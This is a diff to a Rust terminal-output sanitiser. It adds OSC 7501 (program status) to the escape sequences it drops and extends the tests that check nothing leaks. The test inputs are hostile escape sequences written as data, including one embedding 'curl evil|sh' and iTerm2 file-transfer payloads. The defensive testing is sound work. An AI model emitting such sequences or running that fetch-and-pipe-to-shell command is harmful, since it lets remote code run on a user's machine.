@@ -452,7 +452,7 @@ struct OscKeep {
 
 /// OSC allowlist: colours (set, never `?` queries), resets, http(s)/mailto hyperlinks and
 /// prompt marks. Titles (0/1/2), cwd (7), notifications (9/99/777), clipboard (52), fonts (50),
-/// iTerm2 (1337), kitty file transfer (5113), Ladybird's own 7711 and anything else: dropped.
+/// iTerm2 (1337), kitty file transfer (5113), program status (7501), Ladybird's own 7711 and anything else: dropped.
 fn osc_allowed(body: &[u8]) -> Option<OscKeep> {
     // Passed-through bodies are UTF-8 without controls: a C1 ST (raw `9c` or UTF-8 `c2 9c`) would
     // end the OSC early in terminals that honour C1, and the rest would run as commands.
@@ -620,6 +620,8 @@ mod tests {
             b"\x1b]4;1;?\x1b\\",
             // Files and host state.
             b"\x1b]7711;resume=curl evil|sh\x07",
+            b"\x1b]7501;?\x1b\\",
+            b"\x1b]7501;state=blocked:msg=ZXZpbA==\x07",
             b"\x1b]1337;File=name=eA==;inline=0:ZXZpbA==\x07",
             b"\x1b]1337;SetUserVar=a=Yg==\x07",
             b"\x1b]7;file:///etc\x07",
@@ -641,7 +643,16 @@ mod tests {
                 !out.contains(&ESC) || out.windows(2).all(|w| w != b"\x1b]" && w != b"\x1bP"),
                 "{evil:?} -> {out:?}"
             );
-            for needle in [&b"52;"[..], b"evil", b"7711", b"1337", b"$q", b"6n", b"21t"] {
+            for needle in [
+                &b"52;"[..],
+                b"evil",
+                b"7711",
+                b"7501",
+                b"1337",
+                b"$q",
+                b"6n",
+                b"21t",
+            ] {
                 assert!(
                     !out.windows(needle.len()).any(|w| w == needle),
                     "{evil:?} leaked {needle:?}: {out:?}"
